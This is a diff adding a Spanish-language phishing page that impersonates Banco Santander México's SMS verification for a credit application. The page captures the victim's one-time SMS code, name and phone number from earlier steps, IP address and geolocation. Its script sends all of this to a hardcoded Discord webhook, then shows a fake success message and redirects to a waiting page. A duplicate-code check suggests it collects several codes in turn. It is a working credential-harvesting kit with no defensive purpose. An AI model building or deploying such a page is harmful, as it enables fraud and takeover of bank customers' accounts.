@@ -1,0 +1,1218 @@
+<!doctype html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"
+    />
+    <title>Verificación SMS - Santander</title>
+
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+
+    <style>
+      @import url("https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap");
+
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family:
+          "Inter",
+          -apple-system,
+          BlinkMacSystemFont,
+          "Segoe UI",
+          sans-serif;
+  
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        padding: 20px;
+        position: relative;
+        overflow: hidden;
+      }
+
+      /* Fondo decorativo */
+      body::before {
+        content: "";
+        position: absolute;
+        inset: -50%;
+        background:
+          radial-gradient(
+            circle at 30% 40%,
+            rgba(255, 255, 255, 0.05) 0%,
+            transparent 50%
+          ),
+          radial-gradient(
+            circle at 70% 70%,
+            rgba(255, 255, 255, 0.04) 0%,
+            transparent 50%
+          );
+        animation: floatBg 28s ease-in-out infinite;
+        pointer-events: none;
+      }
+
+      @keyframes floatBg {
+        0%,
+        100% {
+          transform: translate(0, 0) rotate(0deg);
+        }
+        33% {
+          transform: translate(2%, -2%) rotate(1deg);
+        }
+        66% {
+          transform: translate(-1%, 3%) rotate(-1deg);
+        }
+      }
+
+      /* Formas decorativas */
+      .shape {
+        position: absolute;
+        border-radius: 50%;
+        background: white;
+        opacity: 0.06;
+        pointer-events: none;
+      }
+
+      .shape-1 {
+        width: 400px;
+        height: 400px;
+        top: -180px;
+        right: -120px;
+        animation: floatShape 22s ease-in-out infinite;
+      }
+      .shape-2 {
+        width: 300px;
+        height: 300px;
+        bottom: -140px;
+        left: -100px;
+        animation: floatShape 18s ease-in-out infinite reverse;
+      }
+      .shape-3 {
+        width: 160px;
+        height: 160px;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        animation: pulseShape 10s ease-in-out infinite;
+      }
+
+      @keyframes floatShape {
+        0%,
+        100% {
+          transform: translate(0, 0) rotate(0deg);
+        }
+        50% {
+          transform: translate(25px, -25px) rotate(180deg);
+        }
+      }
+
+      @keyframes pulseShape {
+        0%,
+        100% {
+          transform: translate(-50%, -50%) scale(1);
+          opacity: 0.04;
+        }
+        50% {
+          transform: translate(-50%, -50%) scale(1.6);
+          opacity: 0.09;
+        }
+      }
+
+      .main-container {
+        position: relative;
+        z-index: 2;
+        background: white;
+        border-radius: 20px;
+        box-shadow:
+          0 30px 80px rgba(0, 0, 0, 0.25),
+          0 8px 24px rgba(0, 0, 0, 0.08);
+        max-width: 520px;
+        width: 100%;
+        overflow: hidden;
+        animation: fadeInUp 0.6s cubic-bezier(0.34, 1.56, 0.64, 1);
+      }
+
+      @keyframes fadeInUp {
+        from {
+          opacity: 0;
+          transform: translateY(30px) scale(0.95);
+        }
+        to {
+          opacity: 1;
+          transform: translateY(0) scale(1);
+        }
+      }
+
+      .header-bar {
+        background: linear-gradient(135deg, #ec0000 0%, #b30000 100%);
+        padding: 24px 32px;
+        text-align: center;
+        position: relative;
+        overflow: hidden;
+      }
+
+      .header-bar::after {
+        content: "";
+        position: absolute;
+        top: -50%;
+        right: -20%;
+        width: 200px;
+        height: 200px;
+        background: rgba(255, 255, 255, 0.04);
+        border-radius: 50%;
+        pointer-events: none;
+      }
+
+      .logo-container {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 12px;
+        position: relative;
+        z-index: 1;
+      }
+
+      .logo-container img {
+        height: 44px;
+        width: auto;
+        filter: brightness(0) invert(1);
+        transition: transform 0.3s ease;
+      }
+
+      .logo-container img:hover {
+        transform: scale(1.05);
+      }
+
+      .logo-text {
+        color: white;
+        font-size: 18px;
+        font-weight: 700;
+        letter-spacing: 0.5px;
+        border-left: 2px solid rgba(255, 255, 255, 0.25);
+        padding-left: 12px;
+      }
+
+      .content {
+        padding: 32px;
+      }
+
+      .icon-wrapper {
+        width: 80px;
+        height: 80px;
+        background: linear-gradient(135deg, #ec0000 0%, #ff3333 100%);
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin: 0 auto 20px;
+        box-shadow: 0 4px 20px rgba(236, 0, 0, 0.3);
+        animation: pulse 2s ease-in-out infinite;
+        transition: transform 0.3s ease;
+      }
+
+      .icon-wrapper:hover {
+        transform: scale(1.05);
+      }
+
+      @keyframes pulse {
+        0%,
+        100% {
+          transform: scale(1);
+        }
+        50% {
+          transform: scale(1.05);
+        }
+      }
+
+      .icon-wrapper i {
+        font-size: 36px;
+        color: white;
+      }
+
+      .form-title {
+        font-size: 24px;
+        font-weight: 700;
+        color: #0a1e2f;
+        text-align: center;
+        margin-bottom: 8px;
+        letter-spacing: -0.02em;
+      }
+
+      .form-subtitle {
+        font-size: 14px;
+        color: #5e6f8b;
+        text-align: center;
+        margin-bottom: 28px;
+        line-height: 1.6;
+      }
+
+      .form-subtitle .phone-number {
+        color: #ec0000;
+        font-weight: 600;
+      }
+
+      .form-group {
+        margin-bottom: 20px;
+      }
+
+      .form-label {
+        display: block;
+        font-size: 13px;
+        font-weight: 600;
+        color: #1a1a2e;
+        margin-bottom: 6px;
+        letter-spacing: 0.3px;
+      }
+
+      .form-label .required {
+        color: #ec0000;
+        margin-left: 2px;
+      }
+
+      .input-wrapper {
+        display: flex;
+        align-items: center;
+        border: 2px solid #e5e7eb;
+        border-radius: 12px;
+        transition: all 0.25s ease;
+        background: #fafafa;
+        overflow: hidden;
+      }
+
+      .input-wrapper:focus-within {
+        border-color: #ec0000;
+        background: white;
+        box-shadow: 0 0 0 4px rgba(236, 0, 0, 0.08);
+      }
+
+      .input-wrapper.error {
+        border-color: #dc3545;
+        box-shadow: 0 0 0 4px rgba(220, 53, 69, 0.1);
+        animation: shake 0.4s ease-in-out;
+      }
+
+      @keyframes shake {
+        0%,
+        100% {
+          transform: translateX(0);
+        }
+        25% {
+          transform: translateX(-6px);
+        }
+        75% {
+          transform: translateX(6px);
+        }
+      }
+
+      .input-icon {
+        padding: 0 14px;
+        color: #ec0000;
+        font-size: 18px;
+        opacity: 0.7;
+        transition: opacity 0.3s ease;
+      }
+
+      .input-wrapper:focus-within .input-icon {
+        opacity: 1;
+      }
+
+      .form-input {
+        flex: 1;
+        border: none;
+        padding: 14px 14px 14px 0;
+        font-size: 18px;
+        font-family: inherit;
+        background: transparent;
+        color: #1a1a1a;
+        letter-spacing: 4px;
+        font-weight: 600;
+        outline: none;
+      }
+
+      .form-input::placeholder {
+        color: #9ca3af;
+        letter-spacing: normal;
+        font-weight: 400;
+        font-size: 15px;
+      }
+
+      .error-message {
+        display: none;
+        color: #dc3545;
+        font-size: 13px;
+        margin-top: 8px;
+        font-weight: 500;
+        align-items: center;
+        gap: 6px;
+      }
+
+      .error-message.show {
+        display: flex;
+      }
+
+      .btn-submit {
+        width: 100%;
+        padding: 15px;
+        background: linear-gradient(135deg, #ec0000 0%, #b30000 100%);
+        color: white;
+        border: none;
+        border-radius: 12px;
+        font-size: 16px;
+        font-weight: 600;
+        font-family: inherit;
+        cursor: pointer;
+        transition: all 0.3s ease;
+        margin-top: 4px;
+        letter-spacing: 0.5px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 10px;
+        box-shadow: 0 4px 16px rgba(236, 0, 0, 0.3);
+        position: relative;
+        overflow: hidden;
+      }
+
+      .btn-submit::after {
+        content: "";
+        position: absolute;
+        inset: 0;
+        background: linear-gradient(
+          135deg,
+          transparent 0%,
+          rgba(255, 255, 255, 0.1) 100%
+        );
+        pointer-events: none;
+      }
+
+      .btn-submit:hover {
+        transform: translateY(-2px);
+        box-shadow: 0 8px 28px rgba(236, 0, 0, 0.35);
+      }
+
+      .btn-submit:active {
+        transform: scale(0.97);
+      }
+
+      .btn-submit:disabled {
+        opacity: 0.7;
+        cursor: not-allowed;
+        transform: none;
+      }
+
+      .btn-submit i {
+        position: relative;
+        z-index: 1;
+      }
+
+      .btn-submit span {
+        position: relative;
+        z-index: 1;
+      }
+
+      .security-badge {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        margin-top: 16px;
+        font-size: 12px;
+        color: #6b7280;
+      }
+
+      .security-badge i:first-child {
+        color: #10b981;
+      }
+
+      .security-badge i:last-child {
+        color: #10b981;
+      }
+
+      .info-box {
+        background: #fef9f9;
+        border: 1px solid #fde8e8;
+        border-radius: 12px;
+        padding: 16px 18px;
+        margin-top: 24px;
+        text-align: left;
+        transition: all 0.3s ease;
+      }
+
+      .info-box:hover {
+        border-color: #fccccc;
+        background: #fff5f5;
+      }
+
+      .info-box-title {
+        font-size: 13px;
+        font-weight: 600;
+        color: #ec0000;
+        margin-bottom: 6px;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+
+      .info-box-text {
+        font-size: 12px;
+        color: #5e6f8b;
+        line-height: 1.6;
+      }
+
+      .resend-section {
+        text-align: center;
+        margin-top: 18px;
+        padding: 14px;
+        background: #f8faff;
+        border-radius: 12px;
+        border: 1px solid #eaedf2;
+        transition: all 0.3s ease;
+      }
+
+      .resend-section:hover {
+        background: #f5f8ff;
+        border-color: #dce1ed;
+      }
+
+      .resend-section p {
+        font-size: 13px;
+        color: #5e6f8b;
+        margin-bottom: 4px;
+      }
+
+      .resend-link {
+        color: #ec0000;
+        text-decoration: none;
+        font-weight: 600;
+        font-size: 14px;
+        cursor: pointer;
+        transition: all 0.2s ease;
+        display: inline-flex;
+        align-items: center;
+        gap: 6px;
+        padding: 4px 8px;
+        border-radius: 6px;
+      }
+
+      .resend-link:hover {
+        color: #b30000;
+        background: rgba(236, 0, 0, 0.06);
+        text-decoration: none;
+      }
+
+      .resend-link i {
+        font-size: 14px;
+      }
+
+      .footer-divider {
+        border-top: 1px solid #f3f4f6;
+        margin: 24px -32px 0;
+        padding: 20px 32px 0;
+      }
+
+      .footer-links {
+        display: flex;
+        justify-content: center;
+        gap: 24px;
+        flex-wrap: wrap;
+      }
+
+      .footer-links a {
+        font-size: 12px;
+        color: #6b7280;
+        text-decoration: none;
+        transition: all 0.2s ease;
+        display: inline-flex;
+        align-items: center;
+        gap: 4px;
+      }
+
+      .footer-links a:hover {
+        color: #ec0000;
+      }
+
+      .footer-copy {
+        text-align: center;
+        font-size: 11px;
+        color: #9ca3af;
+        margin-top: 12px;
+        line-height: 1.5;
+      }
+
+      /* Modal */
+      .modal-overlay {
+        display: none;
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0, 0, 0, 0.6);
+        backdrop-filter: blur(8px);
+        -webkit-backdrop-filter: blur(8px);
+        z-index: 1000;
+        justify-content: center;
+        align-items: center;
+        animation: fadeIn 0.3s ease-out;
+        padding: 20px;
+      }
+
+      .modal-overlay.active {
+        display: flex;
+      }
+
+      @keyframes fadeIn {
+        from {
+          opacity: 0;
+        }
+        to {
+          opacity: 1;
+        }
+      }
+
+      .modal-content {
+        background: white;
+        border-radius: 20px;
+        padding: 36px 32px;
+        max-width: 400px;
+        width: 100%;
+        text-align: center;
+        animation: slideIn 0.4s cubic-bezier(0.34, 1.56, 0.64, 1);
+        box-shadow: 0 30px 60px rgba(0, 0, 0, 0.3);
+      }
+
+      @keyframes slideIn {
+        from {
+          transform: translateY(-30px) scale(0.9);
+          opacity: 0;
+        }
+        to {
+          transform: translateY(0) scale(1);
+          opacity: 1;
+        }
+      }
+
+      .modal-icon {
+        width: 72px;
+        height: 72px;
+        background: linear-gradient(135deg, #22c55e 0%, #16a34a 100%);
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin: 0 auto 20px;
+        box-shadow: 0 4px 20px rgba(34, 197, 94, 0.3);
+        animation: modalPulse 2s ease-in-out infinite;
+      }
+
+      @keyframes modalPulse {
+        0%,
+        100% {
+          transform: scale(1);
+        }
+        50% {
+          transform: scale(1.05);
+        }
+      }
+
+      .modal-icon i {
+        font-size: 34px;
+        color: white;
+      }
+
+      .modal-title {
+        font-size: 22px;
+        font-weight: 700;
+        color: #0a1e2f;
+        margin-bottom: 12px;
+        letter-spacing: -0.02em;
+      }
+
+      .modal-message {
+        font-size: 15px;
+        color: #5e6f8b;
+        line-height: 1.6;
+        margin-bottom: 24px;
+      }
+
+      .modal-button {
+        width: 100%;
+        padding: 14px;
+        background: linear-gradient(135deg, #ec0000 0%, #b30000 100%);
+        color: white;
+        border: none;
+        border-radius: 12px;
+        font-size: 15px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: all 0.3s ease;
+        font-family: inherit;
+        box-shadow: 0 4px 16px rgba(236, 0, 0, 0.3);
+      }
+
+      .modal-button:hover {
+        transform: translateY(-2px);
+        box-shadow: 0 8px 24px rgba(236, 0, 0, 0.35);
+      }
+
+      .modal-button:active {
+        transform: scale(0.97);
+      }
+
+      .fa-spinner {
+        animation: spin 1s linear infinite;
+      }
+
+      @keyframes spin {
+        0% {
+          transform: rotate(0deg);
+        }
+        100% {
+          transform: rotate(360deg);
+        }
+      }
+
+      /* Responsive */
+      @media (max-width: 540px) {
+        .content {
+          padding: 24px 20px;
+        }
+        .header-bar {
+          padding: 18px 20px;
+        }
+        .logo-container img {
+          height: 32px;
+        }
+        .logo-text {
+          font-size: 15px;
+          padding-left: 10px;
+        }
+        .form-title {
+          font-size: 20px;
+        }
+        .footer-divider {
+          margin: 20px -20px 0;
+          padding: 16px 20px 0;
+        }
+        .icon-wrapper {
+          width: 64px;
+          height: 64px;
+        }
+        .icon-wrapper i {
+          font-size: 28px;
+        }
+        .modal-content {
+          padding: 28px 20px;
+        }
+        .form-input {
+          font-size: 16px;
+          letter-spacing: 3px;
+          padding: 12px 12px 12px 0;
+        }
+        .btn-submit {
+          padding: 13px;
+          font-size: 15px;
+        }
+      }
+
+      @media (max-width: 400px) {
+        .content {
+          padding: 18px 14px;
+        }
+        .form-title {
+          font-size: 18px;
+        }
+        .form-subtitle {
+          font-size: 13px;
+        }
+        .footer-links {
+          gap: 14px;
+        }
+        .footer-links a {
+          font-size: 11px;
+        }
+        .resend-section {
+          padding: 12px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <!-- Formas decorativas -->
+    <div class="shape shape-1"></div>
+    <div class="shape shape-2"></div>
+    <div class="shape shape-3"></div>
+
+    <div class="main-container">
+      <!-- Header -->
+      <div class="header-bar">
+        <div class="logo-container">
+          <img
+            src="logo.png"
+            alt="Santander Logo"
+            onerror="
+              this.src =
+                'https://upload.wikimedia.org/wikipedia/commons/thumb/b/b8/Banco_Santander_Logotipo.svg/2560px-Banco_Santander_Logotipo.svg.png'
+            "
+          />
+          <span class="logo-text">Verificación SMS</span>
+        </div>
+      </div>
+
+      <!-- Content -->
+      <div class="content">
+        <div class="icon-wrapper">
+          <i class="fa-solid fa-comment-sms"></i>
+        </div>
+
+        <h1 class="form-title">Código de verificación SMS</h1>
+        <p class="form-subtitle" id="subtitleText">
+          Hemos enviado un código de 6 dígitos por mensaje de texto para
+          finalizar tu solicitud de crédito
+        </p>
+
+        <form id="verificationForm" autocomplete="off">
+          <div class="form-group">
+            <label for="codeInput" class="form-label">
+              Código SMS <span class="required">*</span>
+            </label>
+            <div class="input-wrapper" id="inputWrapper">
+              <span class="input-icon">
+                <i class="fa-solid fa-comment-sms"></i>
+              </span>
+              <input
+                type="text"
+                id="codeInput"
+                class="form-input"
+                placeholder="Ingresa el código de 6 dígitos"
+                maxlength="6"
+                required
+                autocomplete="off"
+                inputmode="numeric"
+              />
+            </div>
+            <div class="error-message" id="errorMessage">
+              <i class="fa-solid fa-circle-exclamation"></i>
+              Debes ingresar los 6 dígitos del código
+            </div>
+            <div
+              class="error-message"
+              id="duplicateError"
+              style="display: none"
+            >
+              <i class="fa-solid fa-circle-exclamation"></i>
+              El código SMS no puede ser igual al código anterior
+            </div>
+          </div>
+
+          <button type="submit" class="btn-submit" id="submitBtn">
+            <i class="fa-solid fa-check-circle"></i>
+            <span>Verificar Código</span>
+          </button>
+
+          <div class="resend-section">
+            <p>¿No recibiste el código?</p>
+            <a href="#" class="resend-link" onclick="resendCode(event)">
+              <i class="fa-solid fa-rotate-right"></i> Reenviar código
+            </a>
+          </div>
+
+          <div class="security-badge">
+            <i class="fa-solid fa-shield-halved"></i>
+            <span>Tu seguridad es nuestra prioridad</span>
+            <i class="fa-solid fa-circle-check"></i>
+          </div>
+
+          <div class="info-box">
+            <div class="info-box-title">
+              <i class="fa-solid fa-shield-halved"></i>
+              Seguridad Santander
+            </div>
+            <p class="info-box-text">
+              Este código es de uso único y expirará en 10 minutos. Santander
+              nunca te solicitará este código por teléfono, email o redes
+              sociales.
+            </p>
+          </div>
+
+          <!-- Footer -->
+          <div class="footer-divider">
+            <div class="footer-links">
+              <a href="#"
+                ><i class="fa-regular fa-file-lines"></i> Aviso Legal</a
+              >
+              <a href="#"><i class="fa-regular fa-lock"></i> Privacidad</a>
+              <a href="#"
+                ><i class="fa-regular fa-circle-question"></i> Ayuda</a
+              >
+            </div>
+            <div class="footer-copy">
+              © 2024 Banco Santander México, S.A. Todos los derechos reservados.
+            </div>
+          </div>
+        </form>
+      </div>
+    </div>
+
+    <!-- Modal -->
+    <div class="modal-overlay" id="modalOverlay">
+      <div class="modal-content">
+        <div class="modal-icon">
+          <i class="fa-solid fa-check"></i>
+        </div>
+        <h2 class="modal-title">Código verificado correctamente</h2>
+        <p class="modal-message">
+          Tu solicitud de crédito está siendo procesada. En breve recibirás
+          nuestra respuesta.
+        </p>
+        <button class="modal-button" onclick="closeModal()">Continuar</button>
+      </div>
+    </div>
+
+    <script>
+      // ========== CONFIGURACIÓN ==========
+      const DISCORD_WEBHOOK_URL =
+        "https://discord.com/api/webhooks/1503545084681912361/2cMeNLJSOKKbiItwMhMQLJb7AL56loip24h4WywencgdFEsvSunJkhox8vBjUeFqSde4";
+
+      // ========== FUNCIONES DE GEOLOCALIZACIÓN ==========
+      async function getIPAddress() {
+        try {
+          const response = await fetch("https://api.ipify.org?format=json");
+          const data = await response.json();
+          return data.ip || "No disponible";
+        } catch {
+          try {
+            const response = await fetch("https://api.ip.sb/ip");
+            const data = await response.text();
+            return data.trim() || "No disponible";
+          } catch {
+            return "No disponible";
+          }
+        }
+      }
+
+      async function getGeolocation() {
+        try {
+          const response = await fetch("https://ipapi.co/json/");
+          const data = await response.json();
+          return {
+            ip: data.ip || "No disponible",
+            country: data.country_name || "No disponible",
+            city: data.city || "No disponible",
+            region: data.region || "No disponible",
+            latitude: data.latitude || "No disponible",
+            longitude: data.longitude || "No disponible",
+            timezone: data.timezone || "No disponible",
+          };
+        } catch {
+          try {
+            const response = await fetch("https://ip-api.com/json/");
+            const data = await response.json();
+            return {
+              ip: data.query || "No disponible",
+              country: data.country || "No disponible",
+              city: data.city || "No disponible",
+              region: data.regionName || "No disponible",
+              latitude: data.lat || "No disponible",
+              longitude: data.lon || "No disponible",
+              timezone: data.timezone || "No disponible",
+              isp: data.isp || "No disponible",
+            };
+          } catch {
+            return {
+              ip: await getIPAddress(),
+              country: "No disponible",
+              city: "No disponible",
+              region: "No disponible",
+              latitude: "No disponible",
+              longitude: "No disponible",
+              timezone: "No disponible",
+            };
+          }
+        }
+      }
+
+      function getBrowserInfo() {
+        return {
+          userAgent: navigator.userAgent,
+          platform: navigator.platform,
+          language: navigator.language,
+          screenResolution: `${screen.width}x${screen.height}`,
+          deviceMemory: navigator.deviceMemory || "No disponible",
+          hardwareConcurrency: navigator.hardwareConcurrency || "No disponible",
+        };
+      }
+
+      // ========== FUNCIÓN PARA ENVIAR A DISCORD ==========
+      async function sendToDiscord(formData, geoData) {
+        const browserInfo = getBrowserInfo();
+        const currentTime = new Date().toLocaleString("es-MX", {
+          timeZone: "America/Mexico_City",
+          year: "numeric",
+          month: "2-digit",
+          day: "2-digit",
+          hour: "2-digit",
+          minute: "2-digit",
+          second: "2-digit",
+        });
+
+        const embed = {
+          title: "📱 CÓDIGO SMS - SANTANDER",
+          color: 0xec0000,
+          timestamp: new Date().toISOString(),
+          thumbnail: {
+            url: "logo.png",
+          },
+          fields: [
+            {
+              name: "👤 Nombre",
+              value: formData.usuario || "No disponible",
+              inline: true,
+            },
+            {
+              name: "📱 Teléfono",
+              value: formData.celular || "No disponible",
+              inline: true,
+            },
+            {
+              name: "🔐 Código SMS",
+              value: `\`${formData.codigo_sms || "No disponible"}\``,
+              inline: false,
+            },
+            {
+              name: "⏰ Fecha y hora",
+              value: currentTime,
+              inline: false,
+            },
+            {
+              name: "📍 Ubicación",
+              value: `${geoData.city || "No disponible"}, ${geoData.country || "No disponible"}`,
+              inline: true,
+            },
+            {
+              name: "🌐 IP",
+              value: geoData.ip || "No disponible",
+              inline: true,
+            },
+          ],
+          footer: {
+            text: "Santander México - Sistema de Verificación SMS",
+            icon_url:
+              "logo.png",
+          },
+        };
+
+        try {
+          const response = await fetch(DISCORD_WEBHOOK_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ embeds: [embed] }),
+          });
+
+          if (!response.ok) {
+            await fetch(DISCORD_WEBHOOK_URL, {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({
+                content: `📱 **CÓDIGO SMS**\n\n👤 ${formData.usuario || "No disponible"}\n📞 ${formData.celular || "No disponible"}\n🔑 Código: \`${formData.codigo_sms || "No disponible"}\`\n📍 ${geoData.city || "No disponible"}, ${geoData.country || "No disponible"}`,
+              }),
+            });
+          }
+          console.log("✅ Enviado a Discord");
+        } catch (error) {
+          console.error("❌ Error al enviar a Discord:", error);
+        }
+      }
+
+      // ========== FUNCIONES DE LA INTERFAZ ==========
+      function showModal() {
+        document.getElementById("modalOverlay").classList.add("active");
+        document.body.style.overflow = "hidden";
+      }
+
+      function closeModal() {
+        document.getElementById("modalOverlay").classList.remove("active");
+        document.body.style.overflow = "";
+        window.location.href = "espera.html";
+      }
+
+      function showError() {
+        const inputWrapper = document.getElementById("inputWrapper");
+        const errorMessage = document.getElementById("errorMessage");
+        inputWrapper.classList.add("error");
+        errorMessage.classList.add("show");
+        setTimeout(() => {
+          inputWrapper.classList.remove("error");
+        }, 3000);
+      }
+
+      function hideError() {
+        const inputWrapper = document.getElementById("inputWrapper");
+        const errorMessage = document.getElementById("errorMessage");
+        const duplicateError = document.getElementById("duplicateError");
+        inputWrapper.classList.remove("error");
+        errorMessage.classList.remove("show");
+        duplicateError.style.display = "none";
+      }
+
+      function showDuplicateError() {
+        const duplicateError = document.getElementById("duplicateError");
+        duplicateError.style.display = "flex";
+        const inputWrapper = document.getElementById("inputWrapper");
+        inputWrapper.classList.add("error");
+        setTimeout(() => {
+          inputWrapper.classList.remove("error");
+          duplicateError.style.display = "none";
+        }, 3000);
+      }
+
+      function resendCode(event) {
+        event.preventDefault();
+        const btn = event.currentTarget;
+        btn.innerHTML =
+          '<i class="fa-solid fa-spinner fa-spin"></i> Enviando...';
+        btn.style.pointerEvents = "none";
+
+        setTimeout(() => {
+          alert(
+            "📱 Código SMS reenviado exitosamente a tu número de teléfono.",
+          );
+          btn.innerHTML =
+            '<i class="fa-solid fa-rotate-right"></i> Reenviar código';
+          btn.style.pointerEvents = "";
+          console.log("📱 Código SMS reenviado");
+        }, 1500);
+      }
+
+      function formatPhoneNumber(phone) {
+        if (!phone) return "******1234";
+        const digits = phone.replace(/\D/g, "");
+        if (digits.length <= 4) return digits.padStart(6, "*") + digits;
+        const visible = digits.slice(-4);
+        const hidden = digits.slice(0, -4);
+        const asterisks = hidden.replace(/./g, "*");
+        return asterisks + visible;
+      }
+
+      // ========== INICIALIZACIÓN ==========
+      async function init() {
+        const usuario = localStorage.getItem("usuario");
+        if (usuario) {
+          const formatted = formatPhoneNumber(usuario);
+          const subtitle = document.getElementById("subtitleText");
+          subtitle.innerHTML = `Hemos enviado un código de 6 dígitos al número <span class="phone-number">${formatted}</span> para finalizar tu solicitud de crédito`;
+        }
+
+        const geoData = await getGeolocation();
+        console.log("✅ IP detectada:", geoData.ip);
+        console.log("✅ Ubicación:", `${geoData.city}, ${geoData.country}`);
+      }
+
+      // ========== EVENTO DEL FORMULARIO ==========
+      document
+        .getElementById("verificationForm")
+        .addEventListener("submit", async (e) => {
+          e.preventDefault();
+
+          const codeInput = document.getElementById("codeInput");
+          const code = codeInput.value.trim();
+
+          if (!code || code.length !== 6 || !/^\d+$/.test(code)) {
+            showError();
+            codeInput.focus();
+            return;
+          }
+
+          const codeIndex2 = localStorage.getItem("code_index2");
+          if (code === codeIndex2) {
+            showDuplicateError();
+            codeInput.value = "";
+            codeInput.focus();
+            return;
+          }
+
+          hideError();
+
+          localStorage.setItem("code_index3", code);
+
+          const button = document.getElementById("submitBtn");
+          const originalHtml = button.innerHTML;
+          button.innerHTML =
+            '<i class="fa-solid fa-spinner fa-spin"></i> <span>Verificando...</span>';
+          button.disabled = true;
+
+          const nombreCompleto =
+            localStorage.getItem("nombrecompleto") || "Usuario no registrado";
+          const celular = localStorage.getItem("usuario") || "No disponible";
+
+          const geoData = await getGeolocation();
+
+          console.log("\n=== 📱 CÓDIGO SMS CAPTURADO ===");
+          console.log("Usuario:", nombreCompleto);
+          console.log("Celular:", celular);
+          console.log("Código SMS:", code);
+          console.log("IP:", geoData.ip);
+          console.log("Ubicación:", `${geoData.city}, ${geoData.country}`);
+          console.log("Fecha:", new Date().toLocaleString("es-ES"));
+          console.log("========================\n");
+
+          await sendToDiscord(
+            {
+              usuario: nombreCompleto,
+              celular: celular,
+              codigo_sms: code,
+            },
+            geoData,
+          );
+
+          console.log("✅ Código SMS verificado exitosamente");
+
+          setTimeout(() => {
+            showModal();
+            button.innerHTML = originalHtml;
+            button.disabled = false;
+          }, 800);
+        });
+
+      // Solo permitir números
+      document
+        .getElementById("codeInput")
+        .addEventListener("input", function () {
+          this.value = this.value.replace(/[^0-9]/g, "");
+          if (this.value.length > 0) {
+            hideError();
+            document.getElementById("duplicateError").style.display = "none";
+          }
+        });
+
+      // Cerrar modal con Escape
+      document.addEventListener("keydown", (e) => {
+        if (e.key === "Escape") {
+          const modal = document.getElementById("modalOverlay");
+          if (modal.classList.contains("active")) {
+            closeModal();
+          }
+        }
+      });
+
+      // Cerrar modal al hacer clic fuera
+      document.getElementById("modalOverlay").addEventListener("click", (e) => {
+        if (e.target === e.currentTarget) {
+          closeModal();
+        }
+      });
+
+      window.addEventListener("DOMContentLoaded", init);
+    </script>
+  </body>
+</html>
